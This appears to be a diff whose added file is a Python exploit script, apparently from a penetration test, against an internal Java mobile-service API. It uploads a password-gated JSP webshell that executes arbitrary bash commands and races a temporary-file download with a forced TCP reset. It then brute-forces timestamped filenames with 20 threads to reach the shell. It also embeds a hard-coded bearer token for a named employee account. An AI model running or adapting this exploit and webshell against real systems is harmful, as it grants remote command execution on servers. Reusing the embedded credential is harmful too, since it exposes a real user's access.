@@ -33,3 +33,191 @@ Cookie: JSESSIONID=....
 Content-Type: application/json
 
 {"module":"MEETING","code":"ONLINE_MEETING_URL","name":"ONLINE_MEETING_URL","value":"GIA_TRI_GOC","description":"...","orgId":1}
+
+
+
+
+
+
+# Author: kh4nhlb
+
+import socket, threading, re, time, struct
+
+PROXY = ("10.255.249.230", 8888)
+TARGET_HOST = "10.30.132.82"
+TARGET_PORT = 8081
+
+#JWT của ứng dụng.
+TOKEN = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiIxODEwOTQiLCJlbXBsb3llZUlkIjo0NzA1NDQsImVtcGxveWVlQ29kZSI6IjE4MTA5NCIsInVzZXJuYW1lIjoiMTgxMDk0IiwiaXN2aXAiOjEsInNzaWQiOiI0ZDc4NGYzNC0xMTE0LTQyNDQtODUxOS02ZGNhYTY5MzlhZWYiLCJkZXZpY2VMb2NhbFNlbmQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0OyBydjoxNTkuMCkgR2Vja28vMjAxMDAxMDEgRmlyZWZveC8xNTkuMEFORCIsImlhdCI6MTc5ODUxMDI2NiwiZXhwIjoxNzk4NTk2NjY2LCJpc3MiOiJ0dWFuZG41QHZpZXR0ZWwuY29tLnZuIn0.NytXGmoDskOjqYw4Xt_Xl4zl6-sabJxm22UVQ5i7AKy0j_WVdMoY9E2R2eJv9v-nTwhxQOsXLgKFDTGOb0JWHQ"
+
+JSP_SHELL = '<%if("d434edb4b643fc69".equals(request.getParameter("k"))){Process p=Runtime.getRuntime().exec(new String[]{"/bin/bash","-c",request.getParameter("c")});java.io.BufferedReader br=new java.io.BufferedReader(new java.io.InputStreamReader(p.getInputStream()));String l;while((l=br.readLine())!=null)out.println(l);}%>'
+PAD_SIZE = 10 * 1024 * 1024  # 10MB
+JSP_FILENAME = "vcspentest.jsp"
+
+def connect_via_proxy():
+    s = socket.socket()
+    s.settimeout(15)
+    s.connect(PROXY)
+    s.send(f"CONNECT {TARGET_HOST}:{TARGET_PORT} HTTP/1.1\r\nHost: {TARGET_HOST}:{TARGET_PORT}\r\n\r\n".encode())
+    resp = s.recv(4096)
+    if b"200" not in resp:
+        raise Exception(f"Proxy CONNECT failed: {resp}")
+    return s
+
+def recv_all(s):
+    s.settimeout(15)
+    data = b""
+    while True:
+        try:
+            chunk = s.recv(16384)
+            if not chunk:
+                break
+            data += chunk
+        except (socket.timeout, ConnectionError):
+            break
+    return data.decode(errors='ignore')
+
+def make_request(filename):
+    body = 'data={"fileName":"' + filename + '","filePath":"' + FILEPATH + '","storage":"storage_4_tmp","type":"5"}'
+    req = (
+        f"POST /ServiceMobile_V02/resources/Files/downloadTmpFile HTTP/1.1\r\n"
+        f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
+        f"Authorization: Bearer {TOKEN}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Content-Length: {len(body)}\r\n"
+        f"Connection: close\r\n"
+        f"\r\n"
+        f"{body}"
+    )
+    return req.encode()
+
+results = {}
+found = threading.Event()
+
+# ============ PHASE 0: Upload file 10MB ============
+print("[Phase 0] Upload JSP webshell 10MB...")
+
+BOUNDARY = "----WebKitFormBoundary7MA4YWxk"
+file_content = (JSP_SHELL + "a" * (PAD_SIZE - len(JSP_SHELL))).encode()
+
+multipart_body = (
+    f"------{BOUNDARY}\r\n"
+    f'Content-Disposition: form-data; name="data"\r\n\r\n'
+    f'{{"type":"5"}}\r\n'
+    f"------{BOUNDARY}\r\n"
+    f'Content-Disposition: form-data; name="file"; filename="{JSP_FILENAME}"\r\n'
+    f"Content-Type: application/octet-stream\r\n\r\n"
+).encode() + file_content + f"\r\n------{BOUNDARY}--\r\n".encode()
+
+upload_req = (
+    f"POST /ServiceMobile_V02/resources/Files/UploadTmpFile HTTP/1.1\r\n"
+    f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
+    f"Authorization: Bearer {TOKEN}\r\n"
+    f"Content-Type: multipart/form-data; boundary=----{BOUNDARY}\r\n"
+    f"Content-Length: {len(multipart_body)}\r\n"
+    f"Connection: close\r\n"
+    f"\r\n"
+).encode() + multipart_body
+
+s = connect_via_proxy()
+s.send(upload_req)
+upload_resp = recv_all(s)
+s.close()
+
+attachment_match = re.search(r'"attachment"\s*:\s*"([^"]+)"', upload_resp)
+if not attachment_match:
+    print("[!] Upload that bai!")
+    print(upload_resp[-500:])
+    exit(1)
+
+FILEPATH = attachment_match.group(1)
+print(f"[*] Upload thanh cong: {FILEPATH}")
+
+# ============ PHASE 1: Lay 1 timestamp lam moc ============
+print("[Phase 1] Lay timestamp moc...")
+
+s = connect_via_proxy()
+s.send(make_request("/vcspentest.jsp"))
+resp = recv_all(s)
+s.close()
+
+timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', resp)
+if not timestamps:
+    print("[!] Khong tim thay timestamp!")
+    print(resp[-400:])
+    exit(1)
+
+t_mid = int(timestamps[0])
+t_min = t_mid - 500
+t_max = t_mid + 500
+print(f"[*] Timestamp moc: {t_mid}")
+print(f"[*] Range: {t_min}..{t_max} (1001 values)")
+
+# ============ PHASE 2: Real + Brute +-500 CUNG LUC ============
+print(f"\n[Phase 2] Real (RST) + brute 1001 GETs...")
+
+def send_real():
+    s = connect_via_proxy()
+    req = make_request("vcspentest.jsp")
+    s.send(req)
+    time.sleep(0.5)
+    s.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
+    s.close()
+    print("[*] Real: sent + RST")
+
+def brute_batch(t_start, t_end):
+    """Moi thread quet 1 batch lien tuc"""
+    for t_val in range(t_start, t_end):
+        if found.is_set():
+            return
+        try:
+            s = connect_via_proxy()
+            get_req = (
+                f"GET /ServiceMobile_V02/{t_val}vcspentest.jsp HTTP/1.1\r\n"
+                f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            ).encode()
+            s.send(get_req)
+            s.settimeout(5)
+            resp = s.recv(8192).decode(errors='ignore')
+            s.close()
+            if resp:
+                status_line = resp.split("\r\n")[0]
+                if "404" not in status_line and "400" not in status_line:
+                    found.set()
+                    results["HIT"] = (t_val, status_line, resp[:800])
+                    print(f"\n[!!!] HIT! T={t_val} | {status_line}")
+                    return
+        except:
+            pass
+
+# Real request
+rt = threading.Thread(target=send_real)
+rt.start()
+
+# Brute force: 20 threads, moi thread ~50 values
+NUM_THREADS = 20
+batch_size = (t_max - t_min + 1) // NUM_THREADS + 1
+brute_threads = []
+for i in range(NUM_THREADS):
+    bs = t_min + i * batch_size
+    be = min(bs + batch_size, t_max + 1)
+    bt = threading.Thread(target=brute_batch, args=(bs, be))
+    brute_threads.append(bt)
+    bt.start()
+
+rt.join(timeout=30)
+for bt in brute_threads:
+    bt.join(timeout=30)
+
+# ============ KET QUA ============
+print(f"\n{'='*50}")
+if "HIT" in results:
+    t_val, status, resp = results["HIT"]
+    print(f"[*] THANH CONG!")
+    print(f"[*] URL: http://{TARGET_HOST}:{TARGET_PORT}/ServiceMobile_V02/{t_val}vcspentest.jsp?cmd=id")
+    print(f"\n{resp}")
+else:
+    print("[!] Khong hit. Chay lai vai lan.")
+
